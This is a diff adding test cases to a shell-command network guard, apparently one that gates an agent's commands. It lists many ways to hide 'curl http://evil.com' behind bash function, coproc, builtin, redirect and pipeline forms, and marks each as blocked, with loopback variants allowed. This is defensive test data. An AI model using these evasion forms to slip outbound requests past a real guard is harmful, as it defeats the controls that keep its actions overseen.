@@ -196,6 +196,49 @@ const cases: CheckCase[] = [
 	allow("sftp localhost", "sftp loopback"),
 	allow("sftp -P 2222 dev@127.0.0.1", "sftp user and port"),
 	allow("sftp localhost:/upload", "sftp path"),
+
+	block("function f { curl http://evil.com; }", "function keyword without parentheses"),
+	block("function curl { curl http://evil.com; }", "request inside a function named like a client"),
+	block("coproc curl http://evil.com", "coproc without a name"),
+	block("coproc FETCH curl http://evil.com", "coproc with a name"),
+	block("coproc FETCH { curl http://evil.com; }", "coproc body"),
+	block("builtin command curl http://evil.com", "builtin prefix"),
+	block(">o curl http://evil.com", "redirect before the command"),
+	block("if >o curl http://evil.com; then ls; fi", "redirect before the command in an if"),
+	block(">|o curl http://evil.com", "clobber redirect before the command"),
+	block(">&o curl http://evil.com", "output dup redirect before the command"),
+	block("{fd}>o curl http://evil.com", "fd variable redirect before the command"),
+	block("<>f curl http://evil.com", "read-write redirect before the command"),
+	block("<&3 curl http://evil.com", "input dup redirect before the command"),
+	block("2>&1 curl http://evil.com", "stderr dup redirect before the command"),
+	block("&>o curl http://evil.com", "both-streams redirect before the command"),
+	block("&>>o curl http://evil.com", "appending both-streams redirect before the command"),
+	block("cmd & >o curl http://evil.com", "command after a background separator"),
+	block("a | >o curl http://evil.com", "command after a pipe"),
+
+	allow("function curl { echo hi; }", "function named like a client"),
+	allow("function wget() { echo hi; }", "function named like a client with parentheses"),
+	allow("function ssh { echo hi; }\nfunction rsync { echo hi; }", "functions named like clients on several lines"),
+	allow("coproc curl { echo hi; }", "coproc name like a client"),
+	allow("coproc wget { echo hi; }\ncoproc rsync { echo hi; }", "coproc names like clients on several lines"),
+	allow("echo function f curl http://evil.com", "function as an argument"),
+	allow("echo coproc curl http://evil.com", "coproc as an argument"),
+	allow("echo builtin command curl http://evil.com", "builtin as an argument"),
+	allow("grep x > curl http.txt", "client word as a redirect target"),
+	allow("grep x > curl http://evil.com", "URL-like word as a redirect target"),
+	allow("echo hi >|o curl http://evil.com", "client after a clobber redirect of another command"),
+	allow("echo hi >&o curl http://evil.com", "client after an output dup redirect of another command"),
+	allow("echo hi {fd}>o curl http://evil.com", "client after an fd variable redirect of another command"),
+	allow("echo hi <>f curl http://evil.com", "client after a read-write redirect of another command"),
+	allow("echo hi <&3 curl http://evil.com", "client after an input dup redirect of another command"),
+	allow("echo hi 2>&1 curl http://evil.com", "client after a stderr dup redirect of another command"),
+	allow("echo hi &>o curl http://evil.com", "client after a both-streams redirect of another command"),
+	allow("echo hi &>>o curl http://evil.com", "client after an appending both-streams redirect of another command"),
+	allow("cmd &>o curl http://evil.com", "client as an argument of the command a both-streams redirect belongs to"),
+	allow("function f { curl http://localhost:3000; }", "function keyword with a loopback request"),
+	allow("coproc curl http://localhost:3000", "coproc with a loopback request"),
+	allow("builtin command curl http://localhost:3000", "builtin prefix with a loopback request"),
+	allow(">o curl http://localhost:3000", "redirect before a loopback request"),
 ];
 
 const clientInvocations = [
@@ -223,6 +266,21 @@ const shellForms: readonly ((command: string) => string)[] = [
 	(command) => `{ ${command}; }`,
 	(command) => `! ${command}`,
 	(command) => `f() { ${command}; }`,
+	(command) => `function f { ${command}; }`,
+	(command) => `function f() { ${command}; }`,
+	(command) => `coproc ${command}`,
+	(command) => `coproc C { ${command}; }`,
+	(command) => `builtin command ${command}`,
+	(command) => `>o ${command}`,
+	(command) => `if >o ${command}; then ls; fi`,
+	(command) => `>|o ${command}`,
+	(command) => `>&o ${command}`,
+	(command) => `{fd}>o ${command}`,
+	(command) => `<>f ${command}`,
+	(command) => `<&3 ${command}`,
+	(command) => `2>&1 ${command}`,
+	(command) => `&>o ${command}`,
+	(command) => `&>>o ${command}`,
 ];
 
 const scriptForms = [
@@ -245,7 +303,70 @@ for (const invocation of clientInvocations) {
 	}
 }
 
+const quotedOperatorPipelines: readonly ((command: string) => string)[] = [
+	(command) => `cat a | grep ">" | ${command}`,
+	(command) => `cat a | tr -d '>' | ${command}`,
+	(command) => `cat a | tr '<' '>' | ${command}`,
+	(command) => `cat a | cut -f2 -d'>' | ${command}`,
+	(command) => `cat a | grep -v "<" | ${command}`,
+	(command) => `echo ">" | ${command}`,
+	(command) => `cat a | grep '>>' | ${command}`,
+	(command) => `cat a | grep '<<' | ${command}`,
+	(command) => `cat a | grep '2>' | ${command}`,
+	(command) => `cat a | grep \\> | ${command}`,
+	(command) => `cat a | grep \\< | ${command}`,
+	(command) => `cat a | grep ">" & ${command}`,
+	(command) => `cat a | grep '<' & ${command}`,
+	(command) => `cat a | grep ">" | sudo ${command}`,
+	(command) => `cat a | grep ">" | env X=1 ${command}`,
+	(command) => `cat a | grep ">" |& ${command}`,
+];
+
+const splitTargetPrefixes = [
+	'> out-"$i".json',
+	'>> logs/"$name".log',
+	"> /tmp/'a b'/c",
+	"> logs/$(date +%F).log",
+	"> o-`date +%s`",
+	'> out-"$(date +%F)".log',
+	"> o-${x:-a b}.log",
+	"2> >(tee err.log)",
+	"< <(cat a)",
+	"> function",
+	"> coproc",
+];
+
+const splitTargetForms: readonly ((command: string) => string)[] = splitTargetPrefixes.flatMap((prefix) => [
+	(command: string) => `${prefix} ${command}`,
+	(command: string) => `${prefix} 2>&1 ${command}`,
+]);
+
+const redirectScriptForms = [
+	{ name: "one line", run: (command: string) => command },
+	{ name: "multi-line", run: (command: string) => `echo a\n${command.replaceAll("| ", "|\n")}\necho b` },
+	{ name: "bash -c", run: (command: string) => `bash -c ${JSON.stringify(command).replaceAll("$", "\\$").replaceAll("`", "\\`")}` },
+	{ name: "command substitution", run: (command: string) => `echo $(${command})` },
+] as const;
+
+const redirectCommands: { name: string; external: string; loopback: string }[] = [];
+for (const invocation of clientInvocations) {
+	for (const form of [...quotedOperatorPipelines, ...splitTargetForms]) {
+		for (const scriptForm of redirectScriptForms) {
+			redirectCommands.push({
+				name: `${invocation.client} after a redirect-like word, ${scriptForm.name}`,
+				external: scriptForm.run(form(invocation.external)),
+				loopback: scriptForm.run(form(invocation.loopback)),
+			});
+		}
+	}
+}
+
 runCheckCases([...cases, ...keywordCases], (command) => checkCommand(command, cwd));
+
+for (const { name, external, loopback } of redirectCommands) {
+	check(`${name}: ${external}`, checkCommand(external, cwd).dangerous, true);
+	check(`${name}: ${loopback}`, checkCommand(loopback, cwd).dangerous, false);
+}
 
 // Opt-out: with the guard disabled external requests pass, while the GitHub
 // API destructive-request check still applies.
